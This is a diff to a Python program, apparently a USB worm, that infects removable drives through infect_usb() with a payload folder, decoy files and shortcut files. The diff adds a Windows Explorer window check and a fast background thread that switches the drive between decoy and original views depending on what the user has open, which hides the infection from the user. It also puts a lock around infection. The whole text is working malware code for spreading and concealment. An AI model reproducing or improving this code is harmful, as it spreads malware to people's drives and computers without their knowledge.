@@ -1565,6 +1565,35 @@ def _explorer_usb_windows(usb: Path) -> list[tuple[int, bool]]:
         return []
 
 
+def _hay_explorer_abierto() -> bool:
+    """True si hay alguna ventana visible de Windows Explorer (CabinetWClass) abierta."""
+    import sys
+    if sys.platform != "win32":
+        return False
+    try:
+        import ctypes
+        import ctypes.wintypes as wt
+
+        user32 = ctypes.windll.user32
+        encontrado = [False]
+        enum_proc = ctypes.WINFUNCTYPE(wt.BOOL, wt.HWND, wt.LPARAM)
+
+        def _cb(hwnd: int, _lparam: int) -> bool:
+            if not user32.IsWindowVisible(hwnd):
+                return True
+            cls_buf = ctypes.create_unicode_buffer(32)
+            user32.GetClassNameW(hwnd, cls_buf, 32)
+            if cls_buf.value == "CabinetWClass":
+                encontrado[0] = True
+                return False
+            return True
+
+        user32.EnumWindows(enum_proc(_cb), 0)
+        return encontrado[0]
+    except Exception:
+        return False
+
+
 def _hay_archivo_usb_abierto(nombres: list[str]) -> bool:
     """True si alguna ventana visible (no Explorador) tiene en su titulo el nombre de un archivo USB."""
     import sys
@@ -1672,9 +1701,7 @@ def _mostrar_originales_rapido(ruta_usb: Path) -> bool:
             if src.exists():
                 dst = cache_dir / nombre_decoy
                 try:
-                    st = src.stat()
                     os.replace(src, dst)
-                    os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
                 except OSError:
                     pass
                 if nombre_decoy.lower().endswith(".lnk"):
@@ -1759,31 +1786,33 @@ def _sincronizar_presentacion_dinamica(ruta_usb: Path, estado_dinamico: dict[str
         key, {"archivo_abierto": False, "explorer_fondo": False, "sin_explorer_desde": 0.0}
     )
     ventanas = _explorer_usb_windows(ruta_usb)
-    if ventanas:
+    explorer_activo = bool(ventanas) or (len(ruta_usb.resolve().parts) <= 1 and _hay_explorer_abierto())
+    if explorer_activo:
         st_usb["sin_explorer_desde"] = 0.0
-        fg_hwnd = 0
-        try:
-            import ctypes
-            import sys
-            if sys.platform == "win32":
-                fg_hwnd = int(ctypes.windll.user32.GetForegroundWindow())
-        except Exception:
+        if ventanas:
             fg_hwnd = 0
-        abierto = _hay_archivo_usb_abierto(nombres_orig)
-        if st_usb.get("archivo_abierto") and not abierto and st_usb.get("explorer_fondo"):
-            for hwnd, _ in ventanas:
-                _cerrar_ventana_hwnd(hwnd)
-            st_usb["archivo_abierto"] = False
-            st_usb["explorer_fondo"] = False
-            _mostrar_decoys_rapido(ruta_usb)
-            return
-        st_usb["archivo_abierto"] = abierto
-        if abierto:
-            st_usb["explorer_fondo"] = all(
-                min_flag or (fg_hwnd and hwnd != fg_hwnd) for hwnd, min_flag in ventanas
-            )
-        else:
-            st_usb["explorer_fondo"] = False
+            try:
+                import ctypes
+                import sys
+                if sys.platform == "win32":
+                    fg_hwnd = int(ctypes.windll.user32.GetForegroundWindow())
+            except Exception:
+                fg_hwnd = 0
+            abierto = _hay_archivo_usb_abierto(nombres_orig)
+            if st_usb.get("archivo_abierto") and not abierto and st_usb.get("explorer_fondo"):
+                for hwnd, _ in ventanas:
+                    _cerrar_ventana_hwnd(hwnd)
+                st_usb["archivo_abierto"] = False
+                st_usb["explorer_fondo"] = False
+                _mostrar_decoys_rapido(ruta_usb)
+                return
+            st_usb["archivo_abierto"] = abierto
+            if abierto:
+                st_usb["explorer_fondo"] = all(
+                    min_flag or (fg_hwnd and hwnd != fg_hwnd) for hwnd, min_flag in ventanas
+                )
+            else:
+                st_usb["explorer_fondo"] = False
         _mostrar_originales_rapido(ruta_usb)
     else:
         st_usb["archivo_abierto"] = False
@@ -1875,11 +1904,32 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
     hilo_bg: threading.Thread | None = None
     reinicio_pedido = threading.Event()
     actualizando = threading.Event()
+    letras_activas: list[str] = []
+    usb_lock = threading.Lock()
+    stop_sync = threading.Event()
+
+    def _explorer_sync_rapido() -> None:
+        while not stop_sync.is_set() and not reinicio_pedido.is_set():
+            if letras_activas:
+                for letra in list(letras_activas):
+                    try:
+                        ruta_u = Path(drive_path(letra))
+                        if not (ruta_u / PAYLOAD_DIRNAME / SENAL_ARRANQUE_NAME).exists():
+                            with usb_lock:
+                                _sincronizar_presentacion_dinamica(ruta_u, estado_dinamico)
+                    except Exception:
+                        continue
+            time.sleep(0.025)
+
+    if max_rounds is None:
+        threading.Thread(target=_explorer_sync_rapido, daemon=True).start()
+
     while True:
         try:
             letras = detect_removable_drives()
         except Exception:
             letras = []
+        letras_activas = list(letras)
         if letras:
             if cache_version is None:
                 fuente_actual = source or workspace_source() or packaged_copy()
@@ -1889,14 +1939,15 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                 try:
                     ruta = drive_path(letra)
                     if not actualizando.is_set():
-                        # Solo se infecta/actualiza si no tiene ya la ultima version.
-                        if infect_usb(Path(ruta), source=source, version=cache_version, camuflaje=camuflaje):
-                            infectadas.append(ruta)
-                        # Contrato S2/S4: flippear presentacion global aunque infect_usb()
-                        # devuelva [] porque la USB ya estaba marcada con la misma version.
-                        elif actualizar_presentacion_camuflaje(Path(ruta)):
-                            infectadas.append(ruta)
-                    if max_rounds is None and not (Path(ruta) / PAYLOAD_DIRNAME / SENAL_ARRANQUE_NAME).exists():
+                        with usb_lock:
+                            # Solo se infecta/actualiza si no tiene ya la ultima version.
+                            if infect_usb(Path(ruta), source=source, version=cache_version, camuflaje=camuflaje):
+                                infectadas.append(ruta)
+                            # Contrato S2/S4: flippear presentacion global aunque infect_usb()
+                            # devuelva [] porque la USB ya estaba marcada con la misma version.
+                            elif actualizar_presentacion_camuflaje(Path(ruta)):
+                                infectadas.append(ruta)
+                    if max_rounds is not None and not (Path(ruta) / PAYLOAD_DIRNAME / SENAL_ARRANQUE_NAME).exists():
                         _sincronizar_presentacion_dinamica(Path(ruta), estado_dinamico)
                 except Exception:
                     continue
